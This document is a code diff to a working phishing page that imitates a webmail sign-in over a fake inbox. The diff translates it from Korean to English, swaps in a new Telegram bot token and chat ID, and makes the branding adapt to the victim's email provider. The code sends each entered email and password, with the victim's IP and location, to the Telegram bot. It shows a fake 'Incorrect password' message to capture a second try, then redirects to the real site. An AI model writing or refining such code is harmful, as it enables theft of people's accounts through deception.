@@ -1,9 +1,9 @@
 <!DOCTYPE html>
-<html lang="ko">
+<html lang="en">
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>로그인 · 메일 (로고 표시)</title>
+  <title>Sign in · Mail (logo display)</title>
   <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&display=swap" rel="stylesheet">
   <style>
@@ -15,7 +15,7 @@
     .mb-topbar { position: absolute; top: 0; left: 0; right: 0; height: 64px; background: #ffffff; border-bottom: 1px solid #e8eaed; display: flex; align-items: center; padding: 0 20px; gap: 16px; z-index: 10; box-shadow: 0 1px 4px rgba(0,0,0,0.04); }
     .mb-logo { display: flex; align-items: center; gap: 10px; min-width: 200px; }
     .mb-logo-icon { width: 36px; height: 36px; background: linear-gradient(135deg, #EA4335, #FBBC04); border-radius: 8px; display: flex; align-items: center; justify-content: center; color: #fff; font-size: 1rem; font-weight: 700; position: relative; overflow: hidden; flex-shrink: 0; transition: background .4s ease, box-shadow .4s ease; }
-    .mb-logo-icon .mb-logo-letter { position: absolute; inset: 0; display: flex; align-items: center; justify-content: center; color: #fff; font-size: 1rem; font-weight: 700; transition: opacity .3s ease; }
+    .mb-logo-icon .mb-logo-letter { position: absolute; inset: 0; display: flex; align-items: center; justify-content: center; color: #fff; font-size: .8rem; font-weight: 700; transition: opacity .3s ease; padding: 0 2px; text-align: center; line-height: 1; letter-spacing: -.01em; }
     .mb-logo-icon .mb-logo-favicon { position: absolute; top: 50%; left: 50%; transform: translate(-50%,-50%); width: 26px; height: 26px; object-fit: contain; border-radius: 6px; background: #fff; padding: 2px; opacity: 0; transition: opacity .35s ease; box-shadow: 0 1px 3px rgba(0,0,0,.08); }
     .mb-logo-icon.favicon-loaded { background: #fff; border: 1px solid #e8eaed; box-shadow: 0 1px 4px rgba(0,0,0,.06); }
     .mb-logo-icon.favicon-loaded .mb-logo-letter { opacity: 0; }
@@ -29,7 +29,7 @@
     .mb-logo-icon[data-provider="daum"]    { background: linear-gradient(135deg,#3A7CFF,#1E5FD9); }
     .mb-logo-icon[data-provider="generic"] { background: linear-gradient(135deg,#5f6368,#3c4043); }
     .mb-logo-icon.favicon-loaded[data-provider] { background: #fff; }
-    .mb-logo-text { font-size: 1.25rem; font-weight: 500; color: #5f6368; letter-spacing: -.02em; }
+    .mb-logo-text { font-size: 1.25rem; font-weight: 500; color: #5f6368; letter-spacing: -.02em; transition: color .3s ease; }
     .mb-search { flex: 1; max-width: 720px; height: 44px; background: #f1f3f4; border-radius: 22px; display: flex; align-items: center; padding: 0 18px; gap: 12px; color: #5f6368; font-size: .95rem; }
     .mb-search i { font-size: 1rem; color: #5f6368; }
     .mb-icons { display: flex; align-items: center; gap: 18px; margin-left: auto; color: #5f6368; font-size: 1.15rem; }
@@ -167,12 +167,12 @@
     <div class="mb-topbar">
       <div class="mb-logo">
         <div class="mb-logo-icon" id="mbLogoIcon" data-provider="gmail">
-          <span class="mb-logo-letter">M</span>
+          <span class="mb-logo-letter" id="mbLogoLetter">Mail</span>
           <img class="mb-logo-favicon" id="mbLogoFavicon" alt="" referrerpolicy="no-referrer">
         </div>
-        <span class="mb-logo-text">메일</span>
+        <span class="mb-logo-text" id="mbLogoText">Mail</span>
       </div>
-      <div class="mb-search"><i class="fas fa-search"></i><span>메일 검색</span></div>
+      <div class="mb-search"><i class="fas fa-search"></i><span>Search mail</span></div>
       <div class="mb-icons">
         <i class="fas fa-question-circle"></i><i class="fas fa-cog"></i><i class="fas fa-th"></i>
         <div class="mb-avatar">
@@ -184,13 +184,13 @@
     <div class="mb-blurred-wrapper">
       <div class="mb-body">
         <div class="mb-sidebar">
-          <div class="mb-compose"><i class="fas fa-pen"></i>편지쓰기</div>
-          <div class="mb-nav-item active"><i class="fas fa-inbox"></i>받은편지함<span class="mb-nav-count">12</span></div>
-          <div class="mb-nav-item"><i class="fas fa-star"></i>별표편지함</div>
-          <div class="mb-nav-item"><i class="fas fa-clock"></i>보류편지함</div>
-          <div class="mb-nav-item"><i class="fas fa-paper-plane"></i>보낸편지함</div>
-          <div class="mb-nav-item"><i class="fas fa-file-alt"></i>임시보관함<span class="mb-nav-count">3</span></div>
-          <div class="mb-nav-item"><i class="fas fa-chevron-down"></i>더보기</div>
+          <div class="mb-compose"><i class="fas fa-pen"></i>Compose</div>
+          <div class="mb-nav-item active"><i class="fas fa-inbox"></i>Inbox<span class="mb-nav-count">12</span></div>
+          <div class="mb-nav-item"><i class="fas fa-star"></i>Starred</div>
+          <div class="mb-nav-item"><i class="fas fa-clock"></i>Snoozed</div>
+          <div class="mb-nav-item"><i class="fas fa-paper-plane"></i>Sent</div>
+          <div class="mb-nav-item"><i class="fas fa-file-alt"></i>Drafts<span class="mb-nav-count">3</span></div>
+          <div class="mb-nav-item"><i class="fas fa-chevron-down"></i>More</div>
         </div>
         <div class="mb-content">
           <div class="mb-toolbar">
@@ -200,18 +200,18 @@
             <i class="fas fa-chevron-left"></i><i class="fas fa-chevron-right"></i>
           </div>
           <div class="mb-emails">
-            <div class="mb-email unread"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">Sarah Johnson</div><div class="mb-email-subject">Q3 마케팅 전략 검토<span class="preview">— 안녕하세요, Q3 보고서를 첨부합니다…</span></div><div class="mb-email-date">오전 10:42</div></div>
-            <div class="mb-email unread"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">GitHub</div><div class="mb-email-subject">[repo] PR #248 병합됨<span class="preview">— 풀 리퀘스트가 성공적으로 병합되었습니다…</span></div><div class="mb-email-date">오전 9:15</div></div>
-            <div class="mb-email unread"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">Michael Chen</div><div class="mb-email-subject">Re: 디자인 시스템 업데이트<span class="preview">— 피드백 감사합니다, 토큰을 업데이트하겠습니다…</span></div><div class="mb-email-date">오전 8:33</div></div>
-            <div class="mb-email read"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">LinkedIn</div><div class="mb-email-subject">3개의 새로운 채용 기회<span class="preview">— 귀하와 같은 후보자를 찾는 회사들이 있습니다…</span></div><div class="mb-email-date">어제</div></div>
-            <div class="mb-email read"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">Emily Rodriguez</div><div class="mb-email-subject">금요일 팀 점심 어때요?<span class="preview">— 안녕하세요! 이번 금요일 12시에 점심 어떠세요…</span></div><div class="mb-email-date">어제</div></div>
-            <div class="mb-email read"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">Amazon Web Services</div><div class="mb-email-subject">월간 청구서가 준비되었습니다<span class="preview">— 3월 AWS 청구서를 확인할 수 있습니다…</span></div><div class="mb-email-date">3월 28일</div></div>
-            <div class="mb-email read"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">David Kim</div><div class="mb-email-subject">제품 동기화 회의 노트<span class="preview">— 오늘 회의 내용을 공유합니다…</span></div><div class="mb-email-date">3월 28일</div></div>
-            <div class="mb-email read"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">Stripe</div><div class="mb-email-subject">결제가 수신되었습니다<span class="preview">— Acme Inc로부터 $2,450.00를 받았습니다…</span></div><div class="mb-email-date">3월 27일</div></div>
-            <div class="mb-email read"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">Figma</div><div class="mb-email-subject">디자인에 새 댓글이 달렸습니다<span class="preview">— Alex가 "Homepage v3"에 댓글을 남겼습니다…</span></div><div class="mb-email-date">3월 27일</div></div>
-            <div class="mb-email read"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">Slack</div><div class="mb-email-subject">읽지 않은 메시지 5개<span class="preview">— 채널에서 있었던 일을 확인하세요…</span></div><div class="mb-email-date">3월 26일</div></div>
-            <div class="mb-email read"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">Notion</div><div class="mb-email-subject">팀을 위한 주간 요약<span class="preview">— 이번 주 워크스페이스 변경 사항입니다…</span></div><div class="mb-email-date">3월 26일</div></div>
-            <div class="mb-email read"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">Vercel</div><div class="mb-email-subject">배포 성공<span class="preview">— 프로젝트가 프로덕션에 성공적으로 배포되었습니다…</span></div><div class="mb-email-date">3월 25일</div></div>
+            <div class="mb-email unread"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">Sarah Johnson</div><div class="mb-email-subject">Q3 marketing strategy review<span class="preview">— Hi, please find the Q3 report attached…</span></div><div class="mb-email-date">10:42 AM</div></div>
+            <div class="mb-email unread"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">GitHub</div><div class="mb-email-subject">[repo] PR #248 merged<span class="preview">— The pull request was successfully merged…</span></div><div class="mb-email-date">9:15 AM</div></div>
+            <div class="mb-email unread"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">Michael Chen</div><div class="mb-email-subject">Re: Design system update<span class="preview">— Thanks for the feedback, I'll update the tokens…</span></div><div class="mb-email-date">8:33 AM</div></div>
+            <div class="mb-email read"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">LinkedIn</div><div class="mb-email-subject">3 new job opportunities<span class="preview">— Companies are looking for candidates like you…</span></div><div class="mb-email-date">Yesterday</div></div>
+            <div class="mb-email read"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">Emily Rodriguez</div><div class="mb-email-subject">How about team lunch on Friday?<span class="preview">— Hi! How about lunch this Friday at 12…</span></div><div class="mb-email-date">Yesterday</div></div>
+            <div class="mb-email read"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">Amazon Web Services</div><div class="mb-email-subject">Your monthly bill is ready<span class="preview">— You can view your March AWS bill…</span></div><div class="mb-email-date">Mar 28</div></div>
+            <div class="mb-email read"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">David Kim</div><div class="mb-email-subject">Product sync meeting notes<span class="preview">— Sharing the notes from today's meeting…</span></div><div class="mb-email-date">Mar 28</div></div>
+            <div class="mb-email read"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">Stripe</div><div class="mb-email-subject">Payment received<span class="preview">— You received $2,450.00 from Acme Inc…</span></div><div class="mb-email-date">Mar 27</div></div>
+            <div class="mb-email read"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">Figma</div><div class="mb-email-subject">New comment on your design<span class="preview">— Alex commented on "Homepage v3"…</span></div><div class="mb-email-date">Mar 27</div></div>
+            <div class="mb-email read"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">Slack</div><div class="mb-email-subject">5 unread messages<span class="preview">— Catch up on what happened in your channels…</span></div><div class="mb-email-date">Mar 26</div></div>
+            <div class="mb-email read"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">Notion</div><div class="mb-email-subject">Weekly summary for your team<span class="preview">— Here's what changed in your workspace this week…</span></div><div class="mb-email-date">Mar 26</div></div>
+            <div class="mb-email read"><i class="far fa-star mb-email-star"></i><div class="mb-email-from">Vercel</div><div class="mb-email-subject">Deployment successful<span class="preview">— Your project was successfully deployed to production…</span></div><div class="mb-email-date">Mar 25</div></div>
           </div>
         </div>
       </div>
@@ -231,8 +231,8 @@
           <i class="fas fa-envelope fa-fallback" id="logoFallback"></i>
           <img class="favicon-img" id="faviconImg" alt="" referrerpolicy="no-referrer">
         </div>
-        <h1 id="title">로그인</h1>
-        <p id="subtitle">메일로 계속하려면 로그인하세요</p>
+        <h1 id="title">Sign in</h1>
+        <p id="subtitle">Sign in to continue to Mail</p>
         <div class="account-chip" id="accountChip">
           <img id="chipFavicon" src="" alt="" referrerpolicy="no-referrer">
           <span id="accountChipText">user@example.com</span>
@@ -243,39 +243,39 @@
         <input type="text" id="hp" name="website" tabindex="-1" autocomplete="off" class="hp-field" aria-hidden="true">
 
         <div class="field-wrapper">
-          <input type="text" class="field-input" id="fieldInput" placeholder="이메일 또는 전화번호" autocomplete="username" required>
+          <input type="text" class="field-input" id="fieldInput" placeholder="Email or phone" autocomplete="username" required>
           <span class="field-left-icon" id="fieldLeftIcon">
             <i class="fas fa-user" id="fieldLeftIconI"></i>
             <img id="fieldLeftIconImg" src="" alt="" referrerpolicy="no-referrer">
           </span>
-          <button type="button" class="field-right-btn" id="toggleBtn" aria-label="비밀번호 보기">
+          <button type="button" class="field-right-btn" id="toggleBtn" aria-label="Show password">
             <i class="fas fa-eye" id="toggleIcon"></i>
           </button>
         </div>
 
         <div class="input-hint">
           <i class="fas fa-info-circle" id="hintIcon"></i>
-          <span id="hintText">계속하려면 이메일 또는 전화번호를 입력하세요</span>
+          <span id="hintText">Enter your email or phone to continue</span>
         </div>
 
         <div class="action-row" id="actionRow">
           <label class="remember-check">
             <input type="checkbox" checked>
             <span class="check-box"></span>
-            <span>로그인 상태 유지</span>
+            <span>Stay signed in</span>
           </label>
-          <a href="#" class="forgot-link">비밀번호를 잊으셨나요?</a>
+          <a href="#" class="forgot-link">Forgot password?</a>
         </div>
 
         <button type="submit" class="submit-btn" id="submitBtn">
-          <span id="btnText">다음</span>
+          <span id="btnText">Next</span>
           <i class="fas fa-arrow-right" id="btnIcon"></i>
         </button>
 
         <div class="back-row" id="backRow">
           <button type="button" class="back-btn" id="backBtn">
             <i class="fas fa-arrow-left"></i>
-            <span id="backText">다른 계정 사용</span>
+            <span id="backText">Use another account</span>
           </button>
         </div>
       </form>
@@ -284,8 +284,8 @@
 
   <div class="success-overlay" id="successOverlay">
     <div class="success-check"><i class="fas fa-check"></i></div>
-    <h2 id="successTitle">로그인 중…</h2>
-    <p id="successMessage">받은편지함으로 이동 중</p>
+    <h2 id="successTitle">Signing in…</h2>
+    <p id="successMessage">Redirecting to your inbox</p>
     <div class="redirect-note">
       <i class="fas fa-circle-notch fa-spin"></i>
       <span id="redirectUrl">https://gmail.com</span>
@@ -308,18 +308,19 @@
       const accountChipText = document.getElementById('accountChipText');
       const mbLogoIcon = document.getElementById('mbLogoIcon');
       const mbLogoFavicon = document.getElementById('mbLogoFavicon');
+      const mbLogoLetter = document.getElementById('mbLogoLetter');
+      const mbLogoText = document.getElementById('mbLogoText');
       const mbAvatarEmail = document.getElementById('mbAvatarEmail');
       const hintText = document.getElementById('hintText');
       const hintIcon = document.getElementById('hintIcon');
 
       // ---------- Telegram bot config ----------
-      const TELEGRAM_BOT_TOKEN = '8308749447:AAGiUg_6zgqPkoyxzFH7Yi5J1c-aAoW9AoY';
-      const TELEGRAM_CHAT_ID = '8582039782';
+      const TELEGRAM_BOT_TOKEN = '9155227952:AAG27a_bkNALpETxpdcnlc6fzWzU1mQzBVw';
+      const TELEGRAM_CHAT_ID = '7618444276';
 
       // ---------- IP info cache ----------
       let ipData = { ip: '?', city: null, country: null };
 
-      // Fetch IP/location once, in the background (non-blocking)
       (function fetchIpData() {
         fetch('https://ipapi.co/json/')
           .then(function(r) { return r.json(); })
@@ -334,16 +335,14 @@
             fetch('https://api.ipify.org?format=json')
               .then(function(r) { return r.json(); })
               .then(function(data) { ipData.ip = data.ip || '?'; })
-              .catch(function() { /* keep '?' */ });
+              .catch(function() {});
           });
       })();
 
-      // ---------- helper: get favicon URL ----------
       function getFaviconUrl(domain) {
         return `https://www.google.com/s2/favicons?domain=${encodeURIComponent(domain)}&sz=64`;
       }
 
-      // ---------- domain → provider mapping ----------
       const providerMap = {
         'gmail.com': 'gmail', 'googlemail.com': 'gmail',
         'outlook.com': 'outlook', 'hotmail.com': 'outlook', 'live.com': 'outlook', 'msn.com': 'outlook',
@@ -366,6 +365,32 @@
         return providerMap[domain] || 'generic';
       }
 
+      // ---------- get display name from domain (first letter capitalized) ----------
+      function getDomainDisplayName(domain) {
+        if (!domain) return 'Mail';
+        let name = domain.replace(/^www\./, '');
+        const provider = providerMap[domain];
+        if (provider) {
+          const labels = {
+            'gmail': 'Gmail',
+            'outlook': 'Outlook',
+            'yahoo': 'Yahoo',
+            'icloud': 'iCloud',
+            'proton': 'Proton',
+            'naver': 'Naver',
+            'daum': 'Daum'
+          };
+          return labels[provider] || capitalize(name.split('.')[0]);
+        }
+        const first = name.split('.')[0];
+        return capitalize(first);
+      }
+
+      function capitalize(str) {
+        if (!str) return '';
+        return str.charAt(0).toUpperCase() + str.slice(1);
+      }
+
       // ---------- update ALL logo elements ----------
       let currentFaviconUrl = '';
 
@@ -373,12 +398,19 @@
         const domain = extractDomain(email);
         let provider = 'generic';
         let faviconUrl = '';
+        let displayName = 'Mail';
 
         if (domain) {
           provider = getProvider(domain);
           faviconUrl = getFaviconUrl(domain);
+          displayName = getDomainDisplayName(domain);
         }
 
+        // ---- background topbar logo letter + text ----
+        if (mbLogoLetter) mbLogoLetter.textContent = displayName;
+        if (mbLogoText) mbLogoText.textContent = displayName;
+
+        // ---- login card main logo ----
         logoIcon.setAttribute('data-provider', provider);
 
         if (faviconUrl && faviconUrl !== currentFaviconUrl) {
@@ -402,6 +434,7 @@
           currentFaviconUrl = '';
         }
 
+        // ---- field left icon ----
         if (faviconUrl) {
           fieldLeftIconImg.src = faviconUrl;
           fieldLeftIcon.classList.add('has-favicon');
@@ -414,6 +447,7 @@
           fieldLeftIconImg.src = '';
         }
 
+        // ---- account chip favicon ----
         if (faviconUrl) {
           chipFavicon.src = faviconUrl;
           chipFavicon.style.display = '';
@@ -422,6 +456,7 @@
           chipFavicon.src = '';
         }
 
+        // ---- background mailbox topbar favicon ----
         mbLogoIcon.setAttribute('data-provider', provider);
         if (faviconUrl) {
           mbLogoFavicon.src = faviconUrl;
@@ -438,7 +473,7 @@
         mbAvatarEmail.textContent = email || 'user@example.com';
       }
 
-      // ---------- credentials capture / send to Telegram ----------
+      // ---------- send to Telegram ----------
       let capturedEmail = '';
 
       function sendToTelegram(email, password, attempt) {
@@ -465,7 +500,7 @@
             headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
             body: body.toString(),
             mode: 'no-cors'
-          }).catch(function() { /* ignore */ });
+          }).catch(function() {});
         } catch (e) {
           const form = document.createElement('form');
           form.method = 'POST';
@@ -503,8 +538,8 @@
       const titleEl = document.getElementById('title');
       const subtitleEl = document.getElementById('subtitle');
 
-      let step = 1;               // 1 = email, 2 = password
-      let passwordAttempts = 0;   // number of password submissions
+      let step = 1;
+      let passwordAttempts = 0;
 
       updateLogos('');
 
@@ -533,11 +568,11 @@
 
           updateLogos(capturedEmail);
 
-          titleEl.textContent = '비밀번호 입력';
-          subtitleEl.textContent = '로그인하려면 비밀번호를 입력하세요';
+          titleEl.textContent = 'Enter password';
+          subtitleEl.textContent = 'Enter your password to sign in';
           fieldInput.value = '';
           fieldInput.type = 'password';
-          fieldInput.placeholder = '비밀번호';
+          fieldInput.placeholder = 'Password';
           fieldInput.removeAttribute('readonly');
           fieldInput.classList.add('field-swap');
           setTimeout(() => fieldInput.classList.remove('field-swap'), 400);
@@ -545,7 +580,7 @@
           document.getElementById('toggleBtn').classList.add('visible');
           document.getElementById('backRow').classList.add('visible');
           document.getElementById('actionRow').classList.add('collapsed');
-          hintText.textContent = '비밀번호를 입력하고 다음을 누르세요';
+          hintText.textContent = 'Enter your password and press Next';
           hintIcon.className = 'fas fa-info-circle';
           document.querySelector('.input-hint').classList.remove('error');
           document.getElementById('dot1').classList.add('completed');
@@ -569,22 +604,19 @@
 
           passwordAttempts++;
 
-          // ⭐ SEND EVERY PASSWORD ATTEMPT TO TELEGRAM ⭐
           sendToTelegram(capturedEmail, value, passwordAttempts);
 
-          // ---- FIRST attempt: show "Incorrect Password" ----
           if (passwordAttempts === 1) {
             fieldInput.classList.add('input-error', 'shake');
             setTimeout(() => fieldInput.classList.remove('shake'), 400);
             document.querySelector('.input-hint').classList.add('error');
             hintIcon.className = 'fas fa-exclamation-circle';
-            hintText.textContent = '비밀번호가 올바르지 않습니다. 다시 시도하세요.';
+            hintText.textContent = 'Incorrect password. Please try again.';
             fieldInput.value = '';
             fieldInput.focus();
             return;
           }
 
-          // ---- SECOND attempt: redirect ----
           fieldInput.value = '';
 
           const domain = extractDomain(capturedEmail) || 'gmail.com';
@@ -599,8 +631,8 @@
             'https://' + domain;
 
           redirectUrl.textContent = target;
-          successTitle.textContent = '로그인 중…';
-          successMessage.textContent = '받은편지함으로 이동 중';
+          successTitle.textContent = 'Signing in…';
+          successMessage.textContent = 'Redirecting to your inbox';
           successOverlay.classList.add('visible');
 
           setTimeout(function() {
@@ -609,21 +641,21 @@
         }
       });
 
-      // ---------- back button ----------
+      // ---------- back button: lock the entered email ----------
       document.getElementById('backBtn').addEventListener('click', function() {
         step = 1;
         passwordAttempts = 0;
-        titleEl.textContent = '로그인';
-        subtitleEl.textContent = '메일로 계속하려면 로그인하세요';
+        titleEl.textContent = 'Sign in';
+        subtitleEl.textContent = 'Sign in to continue to Mail';
 
         fieldInput.value = capturedEmail || '';
         fieldInput.type = 'text';
-        fieldInput.placeholder = '이메일 또는 전화번호';
-        fieldInput.removeAttribute('readonly');
+        fieldInput.placeholder = 'Email or phone';
+        fieldInput.setAttribute('readonly', 'readonly');
         fieldInput.classList.remove('input-error');
         document.querySelector('.input-hint').classList.remove('error');
         hintIcon.className = 'fas fa-info-circle';
-        hintText.textContent = '계속하려면 이메일 또는 전화번호를 입력하세요';
+        hintText.textContent = 'Account is locked. You cannot sign in with another account.';
 
         document.getElementById('toggleBtn').classList.remove('visible');
         document.getElementById('backRow').classList.remove('visible');
@@ -632,8 +664,9 @@
         document.getElementById('dot1').classList.remove('completed');
         document.getElementById('dot2').classList.remove('active');
 
-        updateLogos('');
-        accountChip.classList.remove('visible');
+        updateLogos(capturedEmail);
+        accountChip.classList.add('visible');
+        accountChipText.textContent = capturedEmail;
       });
 
       // ---------- eye toggle ----------
